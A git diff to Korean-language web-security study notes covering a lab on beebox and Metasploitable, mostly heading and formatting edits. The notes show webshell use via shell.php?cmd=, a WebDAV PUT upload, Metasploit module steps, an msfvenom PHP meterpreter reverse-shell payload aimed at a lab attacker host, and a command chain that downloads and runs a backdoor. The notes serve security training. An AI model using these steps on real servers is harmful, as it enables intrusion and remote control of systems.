@@ -216,17 +216,9 @@
       - [**디렉터리 리스팅(리스팅)**](#디렉터리-리스팅리스팅)
         - [beebox 소스코드 점검](#beebox-소스코드-점검)
       - [**불필요한 메서드 허용**](#불필요한-메서드-허용)
-        - [실습-1: 수동 실습](#실습-1-수동-실습)
-          - [1-1 취약점 탐색](#1-1-취약점-탐색)
+      - [실습-1: 수동 실습: 취약점 탐색](#실습-1-수동-실습-취약점-탐색)
           - [1-2 취약점을 이용한 공격](#1-2-취약점을-이용한-공격)
         - [실습-2: 자동화 실습](#실습-2-자동화-실습)
-          - [2-1 MSF 콘솔 실행](#2-1-msf-콘솔-실행)
-          - [2-2 Metasploit의 HTTP PUT 관련 모듈 검색](#2-2-metasploit의-http-put-관련-모듈-검색)
-          - [2-3 Metasploit의 HTTP PUT 모듈 선택](#2-3-metasploit의-http-put-모듈-선택)
-          - [2-4 선택한 모듈의 설정 옵션 확인](#2-4-선택한-모듈의-설정-옵션-확인)
-          - [2-5 PHP 기반 Meterpreter Reverse Shell Payload 생성](#2-5-php-기반-meterpreter-reverse-shell-payload-생성)
-          - [2-6 Reverse Shell Payload 업로드](#2-6-reverse-shell-payload-업로드)
-          - [2-7 핸들러 실행](#2-7-핸들러-실행)
       - [**백업 및 임시파일 존재**](#백업-및-임시파일-존재)
       - [**주석 내 중요정보 노출**](#주석-내-중요정보-노출)
       - [**에러 처리 미흡(에러 페이지내 서버 정보 노출 등)**](#에러-처리-미흡에러-페이지내-서버-정보-노출-등)
@@ -2341,19 +2333,25 @@ ls -al /usr/share/nmap/scripts | grep ftp
     - `192.168.189.130/bWAPP/documents/`에 들어가서 확인하기<br>
     ![1797531134485](image/application_security/1797531134485.png)
 
-공격자 PC (Firefox)                    beebox (192.168.189.130)
-      │                                        │
-      │  1. FTP로 shell.php 업로드             │
-      │ ──────────────────────────────────────>│
-      │                                        │  /bWAPP/documents/shell.php 저장
-      │                                        │
-      │  2. 브라우저로 접근                     │
-      │  GET /bWAPP/documents/shell.php?cmd=id │
-      │ ──────────────────────────────────────>│
-      │                                        │  PHP가 id 명령 실행
-      │  3. 결과 반환                           │
-      │ <──────────────────────────────────────│
-      │  "www-data"                            │
+```mermaid
+sequenceDiagram
+    participant A as 공격자 PC (Firefox)
+    participant S as beebox (192.168.189.130)
+
+    rect rgb(255, 235, 205)
+    A->>S: ① FTP로 shell.php 업로드
+    Note right of S: /bWAPP/documents/shell.php 저장
+    end
+
+    rect rgb(205, 230, 255)
+    A->>S: ② GET /bWAPP/documents/shell.php?cmd=id
+    Note right of S: PHP가 id 명령 실행
+    end
+
+    rect rgb(210, 245, 210)
+    S-->>A: ③ 결과 반환 "www-data"
+    end
+```
 
 #### webshell 업로드하기
 
@@ -2399,9 +2397,9 @@ meterpreter 세션 열림 → Kali가 피해자 조종 (sysinfo 등)
     ![1797490994956](image/application_security/1797490994956.png)
 - 웹 서버 실행<br>
     ![1797491021954](image/application_security/1797491021954.png)
-- 핸들러 실행
+- 핸들러 실행<br>
     ![1797491142715](image/application_security/1797491142715.png)
-- 192.168.189.130/bWAPP/documents/shell.php?cmd=명령어
+- `192.168.189.130/bWAPP/documents/shell.php?cmd=명령어`
     - 명령어에 아래의 명령을 한 번에 붙여서 입력해야 한다.
     1. 비박스에 backdoor.elf파일을 /tmp 디렉토리에 다운로드하는 명령어.
     2. 실행권한 설정
@@ -2418,7 +2416,7 @@ meterpreter 세션 열림 → Kali가 피해자 조종 (sysinfo 등)
 ## **1. 웹 서비스란 무엇인가**
 
 - 웹 서비스란 **인터넷을 통해 브라우저로 접속하여 사용하는 서비스**를 의미한다.
-- 로그인, 게시글 조회, 상품 구매 등 우리가 흔히 하는 모든 행동은 클라이언트의 **요청(Request)**과 서버의 **응답(Response)**의 반복으로 이루어진다.
+- 로그인, 게시글 조회, 상품 구매 등 우리가 흔히 하는 모든 행동은 클라이언트의 **요청(Request)** 과 서버의 **응답(Response)** 의 반복으로 이루어진다.
 - 사용자는 화면에서 버튼을 클릭하지만, 실제로는 웹 브라우저가 서버로 HTTP 요청을 전송하는 구조다.
 
 > 💡 **핵심**
@@ -2555,7 +2553,7 @@ meterpreter 세션 열림 → Kali가 피해자 조종 (sysinfo 등)
 ---
 
 - Burp Suite는 **MitM(Man-In-The-Middle) HTTP 프록시** 도구
-- MitM이란 통신 당사자 사이에 **중간자(Middle)**가 존재하는 구조
+- MitM이란 통신 당사자 사이에 **중간자(Middle)** 가 존재하는 구조
 
 - Burp Suite 사용 시 통신 흐름:
 
@@ -2875,7 +2873,7 @@ HTTP 특징은 비연결성, 무상태성이 있다.
 ---
 
 - 쿠키는 사용자 브라우저에 저장되는 특성상 **탈취와 변조가 가능**해 보안상 중요한 정보를 담기 어렵다.
-- 이를 보완하기 위해 **세션(Session)**을 사용한다.
+- 이를 보완하기 위해 **세션(Session)** 을 사용한다.
 - 세션이라는 값은 서버에서 관리한다. 30분 \~ 1시간 동안 동작을 하지 않으면 로그인이 풀리는 경우가 있다. 서버는 세션이 30분 \~ 1시간 동안 세션을 사용하지 않거나 로그아웃을 하면 서버에서 세션을 삭제한다. 이 시간 뒤에 요청을 보내면 누구인지 모른다. 따라서 session time out된 다음 로그인하려면 로그인이 되지 않는다.
 
 ## **7. 세션(Session)**
@@ -2999,7 +2997,10 @@ Set-Cookie: session_id=abc123          ← 헤더
 | 헤더 | 설명 |
 | --- | --- |
 | `Server` | 웹 서버의 소프트웨어 및 버전 정보. 노출된 버전을 통해 알려진 취약점(CVE)이 있는지 수집하는 용도로 악용될 수 있음 |
-| `Set-Cookie` | 서버가 클라이언트에게 세션 쿠키를 새로 발급할 때 사용. `HttpOnly`(스크립트 접근 차단), `Secure`(HTTPS 전송) 같은 보안 속성이 빠져 있는지 확인하여 **쿠키 탈취 취약점**을 진단 |
+| `Set-Cookie` | 서버가 클라이언트에게 세션 쿠키를 새로 발급할 때 사용. `HttpOnly`(스크립트 접근 차단), `Secure`(HTTPS 전송) 같은 보안 속성이 빠져 있는지 확인하여 **쿠키 탈취 취약점**을 진단|
+
+- HttpOnly 속성이 적용되어 있으면 세션 탈취를 하기 어렵다. 이 속성은 개발자 도구 > Storage > Cookie > HttpOnly true 설정을 하면 된다. 
+- Secure역할: HTTP 통신은 취약해서 사용자를 나타내는 값(PHPSESSID)을 true로 설정하면 HTTP 통신할 때는 PHPSESSID값을 보내지 않고 HTTPS 통신을 할 때만 PHPSESSID값을 보낸다.
 
 ### **9.3 HTTP Method와 보안 위협**
 
@@ -3110,9 +3111,7 @@ Set-Cookie: session_id=abc123          ← 헤더
 | 7 | 웹셸의 동작 원리 이해 | PHP의 외부 입력 처리 및 시스템 명령어 실행 위험 이해 |
 | 8 | 실행 권한 분석 | 웹 서버 프로세스의 실행 계정 및 권한 확인 |
 
-##### 실습-1: 수동 실습
-
-###### 1-1 취약점 탐색
+#### 실습-1: 수동 실습: 취약점 탐색
 
 **DIRB를 활용한 웹 서버 디렉터리 및 파일 탐색**
 
@@ -3138,7 +3137,7 @@ Set-Cookie: session_id=abc123          ← 헤더
 
 ![1797561012129](image/application_security/1797561012129.png)
 - dirb: 사전(wordlist)에 있는 이름들을 하나씩 요청해서, 점검 대상에 숨겨진 디렉터리·파일이 있는지 찾아보는 작업
-- 위에 표시는 웹 서버에서 /dav/라는 디렉터리 경로가 발견되었다는 의미입니다.
+- 위에 표시는 웹 서버에서 /dav/라는 디렉터리 경로가 발견되었다는 의미이다.
 - dav라는 의심되는 경로가 존재한다. WebDAV 기능을 한다. WebDAV는 파일을 업로드, 수정, 삭제를 하는 기능을 지원한다.
 
 메타를 기준으로 WORDLIST_FILES가 있는지 검색해서 페이지가 존재하는지 확인한다.
@@ -3304,14 +3303,14 @@ Burp Suite의 Repeater를 통해 PHP 기반의 웹셸(Web Shell) 코드가 포�
 
 실습-1의 취약점 탐색 단계는 동일
 
-###### 2-1 MSF 콘솔 실행
+**2-1 MSF 콘솔 실행**
 
 kali linux 터미널에서 다음과 같이 실행한다.
 
 ![1797568469343](image/application_security/1797568469343.png)
 - metasploitable 실행: sudo msfconsole -q
 
-###### 2-2 Metasploit의 HTTP PUT 관련 모듈 검색
+**2-2 Metasploit의 HTTP PUT 관련 모듈 검색**
 
 앞서 Burp Suite를 이용하여 수동으로 분석한 HTTP PUT 메서드와 관련된 기능을 Metasploit Framework에서 제공하는지 확인하기 위한 과정
 
@@ -3321,7 +3320,7 @@ search http_put
 
 ![1797568529588](image/application_security/1797568529588.png)
 
-###### 2-3 Metasploit의 HTTP PUT 모듈 선택
+**2-3 Metasploit의 HTTP PUT 모듈 선택**
 
 앞서 검색한 모듈 목록에서 인덱스 번호가 0번인 모듈을 선택
 
@@ -3333,7 +3332,7 @@ use 0
 - 0번 사용
 - 명확하게 얘기하면 exploit이 있어야 공격 모듈인데, 앞에 scanner라고 써있다.
 
-###### 2-4 선택한 모듈의 설정 옵션 확인
+**2-4 선택한 모듈의 설정 옵션 확인**
 
 `show options`는 현재 선택된 모듈의 설정 항목과 기본값, 필수 설정 여부 및 각 항목의 설명을 확인하기 위한 명령어이다.
 
@@ -3373,7 +3372,7 @@ show options
 ![1797568878844](image/application_security/1797568878844.png)
 - `http://192.168.189.129/dav/` 주소에 들어가면 `msf_http_put_test.txt` 파일이 업로드가 되었다.
 
-###### 2-5 PHP 기반 Meterpreter Reverse Shell Payload 생성
+**2-5 PHP 기반 Meterpreter Reverse Shell Payload 생성**
 
 **💡 Reverse Shell Payload란?**
 
@@ -3408,9 +3407,7 @@ sudo msfvenom -p php/meterpreter/reverse_tcp LHOST=192.168.189.128 LPORT=8888 -f
 ![1797692788701](image/application_security/1797692788701.png)
 - 파일 내용 확인
 
-###### 2-6 Reverse Shell Payload 업로드
-
-**2-6-1 MSF 콘솔 모듈 옵션 설정**
+**2-6-1 Reverse Shell Payload 업로드: MSF 콘솔 모듈 옵션 설정**
 
 ```bash
 set PATH /dav
@@ -3452,9 +3449,7 @@ exploit
 - 코드는 실행됐지만, 그 연결을 받아줄 프로그램(핸들러)이 칼리에서 미리 켜져 있지 않으면 연결이 거부되고 끝난다. 결과가 브라우저가 아니라 핸들러 쪽에 나타나는 구조이다.
 - 그래서 이 파일에 접속하기 전에 칼리에서 핸들러를 먼저 실행해 포트를 열어 놓아야 한다.
 
-###### 2-7 핸들러 실행
-
-**2-7-1 MSF 콘솔 추가 오픈**
+**2-7-1 핸들러 실행: MSF 콘솔 추가 오픈**
 
 실행 중인 터미널에서 새로운 탭을 오픈 한 후 MSF 콘솔을 실행 한다.
 
@@ -3522,7 +3517,7 @@ exploit
 > 
 > ### 동작 원리
 > 
-> 리버스 셸은 대상 시스템에서 실행되는 **페이로드(Payload)**와 외부 시스템에서 연결을 처리하는 **핸들러(Handler)**로 구성된다.
+> 리버스 셸은 대상 시스템에서 실행되는 **페이로드(Payload)** 와 외부 시스템에서 연결을 처리하는 **핸들러(Handler)** 로 구성된다.
 > 
 > 대상 시스템에서 시작된 역방향 TCP 연결을 기반으로 Meterpreter 세션이 형성되면 두 시스템 간의 양방향 통신이 가능해진다.
 
@@ -3578,7 +3573,7 @@ html 페이지 > 우클릭 > View Page Source
 ##### 서버 설정 미흡 취약점 실습: 비박스 대상
 
 1. 비박스 서버 대상으로 디렉터리 스캔
-    - dirb 이용
+    - dirb 이용<br>
     ![1797571066181](image/application_security/1797571066181.png)
 2. WebDAV 경로 확인<br>
     ![1797571185874](image/application_security/1797571185874.png)
@@ -3608,7 +3603,7 @@ html 페이지 > 우클릭 > View Page Source
 
 ## **부적절한 인증 및 인가**
 
-- **인증(Authentication)** 또는 **인가(Authorization)**에 대한 검증 로직이 잘못 구현되었을 때 발생하는 취약점
+- **인증(Authentication)** 또는 **인가(Authorization)** 에 대한 검증 로직이 잘못 구현되었을 때 발생하는 취약점
 - 공격자는 이를 악용하여 다음과 같은 행위를 수행 가능
     - 다른 학생의 게시글 수정·삭제
     - 관리자 페이지 접근
